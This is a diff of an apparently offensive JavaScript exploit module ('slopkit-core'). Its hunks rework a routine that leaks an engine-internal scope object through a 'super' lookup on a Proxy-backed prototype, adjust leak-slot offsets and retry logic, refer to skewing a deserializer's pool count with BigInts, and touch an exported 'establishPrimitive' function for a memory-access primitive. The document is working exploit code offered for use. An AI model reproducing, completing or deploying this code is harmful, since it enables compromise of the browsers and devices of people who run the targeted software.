@@ -28,7 +28,6 @@ setTimeout(function () {
   } catch (e) {}
 }, 0);
 const AUTO_RETRY_DELAY_MS = 50;
-const DEFAULT_MAX_ATTEMPTS = 64;
 
 // K sets the BigInt/object mix, and therefore how far the deserializer's pool
 // count runs ahead of the serializer's (BigInts pool on the read side only).
@@ -107,7 +106,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-2";
+const REVISION = "slopkit-core-1";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -600,7 +599,7 @@ function startAttempt() {
   } catch {}
   emit(
     "ATTEMPT-START",
-    `revision=${REVISION}-attempt-persisted=${attemptPersisted}` +
+    `attempt-persisted=${attemptPersisted}` +
       `-capture-ms=${CAPTURE_DELAY_MS}-compose-ms=${COMPOSE_DELAY_MS}`,
   );
   try {
@@ -618,43 +617,23 @@ function startAttempt() {
 }
 
 function leakScopeObject() {
-  const variants = [
-    class {
-      leak() {
-        return super.foo;
-      }
-    },
-    class {
-      leak() {
-        return super["foo"];
-      }
-    },
-    class {
-      leak() {
-        return super["f" + "oo"];
-      }
-    },
-  ];
-
-  for (const Leaker of variants) {
-    Leaker.prototype.__proto__ = new Proxy(
-      {},
-      {
-        get(target, property, receiver) {
-          return receiver;
-        },
-      },
-    );
-
-    const leak = Leaker.prototype.leak;
-    let result;
-    for (let i = 0; i < 64; i++) result = leak();
-    if (result !== undefined && result !== null) return result;
+  class Leaker {
+    leak() {
+      return super.foo;
+    }
   }
-
-  const fallback = {};
-  fallback.foo = fallback;
-  return fallback;
+  Leaker.prototype.__proto__ = new Proxy(
+    {},
+    {
+      get: function (target, property, receiver) {
+        return receiver;
+      },
+    },
+  );
+  const leak = Leaker.prototype.leak;
+  return (function () {
+    return leak();
+  })();
 }
 
 function prepareSymbolWrapper(F) {
@@ -1629,7 +1608,7 @@ export function establishPrimitive(options) {
   attemptCeiling =
     typeof opts.maxAttempts === "number" && opts.maxAttempts > 0
       ? opts.maxAttempts
-      : DEFAULT_MAX_ATTEMPTS;
+      : 0;
 
   running = true;
   stopped = false;
@@ -1645,7 +1624,7 @@ export function establishPrimitive(options) {
   });
 }
 
-// Unique per MODULE INSTANCE. Two different core module URLs produce two different objects,
+// Unique per MODULE INSTANCE. Two different "./core.js?v=N" URLs produce two different objects,
 // which is exactly the skew that silently broke promotion once. aio.html compares this against
 // mem.js's re-exported copy and refuses to run if they differ.
 export const CORE_INSTANCE = { id: "core.js", t: Date.now(), r: Math.random() };
